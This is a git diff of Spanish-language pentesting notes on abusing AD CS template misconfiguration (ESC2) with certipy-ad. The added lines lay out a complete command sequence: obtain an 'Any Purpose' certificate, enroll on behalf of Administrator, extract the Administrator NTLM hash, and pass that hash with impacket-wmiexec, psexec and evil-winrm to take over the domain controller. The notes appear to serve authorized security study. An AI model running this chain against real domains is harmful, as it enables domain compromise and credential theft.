@@ -34,7 +34,7 @@ Requisitos (todos deben cumplirse):
 
 ```bash 
 # Buscar certificados vulnerables 
-❯ certipy-ad find -u 'user' -p 'P@$$w0rd123!' -dc-ip IP_DC -vulnerable -stdout
+❯ certipy-ad find -u user@domain.local -p 'P@$$w0rd123!' -dc-ip IP_DC -vulnerable -stdout
 
 Donde se obtiene:
 	- CA Name 
@@ -49,14 +49,33 @@ Donde:
 	Certificate Authorities
 	    CA Name     : Orion-CA            → -ca
 	    DNS Name    : COMET.orion.local   → -target
-
-Paso 0:
-# Obtener el SID
-❯ certipy-ad account -u user@domain.local -p 'P@$$w0rd123!' -dc-ip IP_DC -user administrator read
 ```
 
 ## ESC 2 - Forma1: Directa 
 
-```bash 
+```bash
+Paso 1:
+# Solicitar un certificado usando el template con EKU 'Any Purpose' y se obtiene un archivo llamado 'user.pfx'
+❯ certipy-ad req -u user@domain.local -p 'P@$$w0rd123!' -ca 'CA_Name' -target DNS_Name -dc-ip IP_DC -template 'Template_Name'
+ 
+Paso 2:
+# Solicitar un certificado a nombre de Administrator usando el certificado Any Purpose como agente contra un template de autenticación que permita enrollment on-behalf-of
+❯ certipy-ad req -u user@domain.local -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA_Name' -template 'User' -target DNS_Name -on-behalf-of 'Domain(NetBIOS)\Administrator' -pfx user.pfx
 
+	# template = Utilizar una plantilla por defecto (User)
+	# on-behalf-of = Significa "en nombre de". Le dice a la CA: "soy un Enrollment Agent y pido este certificado para otro usuario"
+
+NOTA:
+	- Se obtiene un archivo llamado 'administrator.pfx'
+	- El formato de -on-behalf-of es 'DOMINIO\usuario', con el nombre 'NetBIOS' del dominio (ORION), no el 'FQDN' (orion.local).
+
+Paso 3:
+# Autenticarse usando el certificado obteniendo un TGT para obtener el HASH NTLM
+❯ certipy-ad auth -pfx administrator.pfx -domain domain.local -dc-ip IP_DC
+
+Paso 4:
+# Conectarse al server como Administrator 
+❯ impacket-wmiexec -hashes LM:NThash administrator@IP_DC
+❯ impacket-psexec administrator@<IP> -hashes :NThash
+❯ evil-winrm -i IP_DC -u Administrator -H NThash
 ```
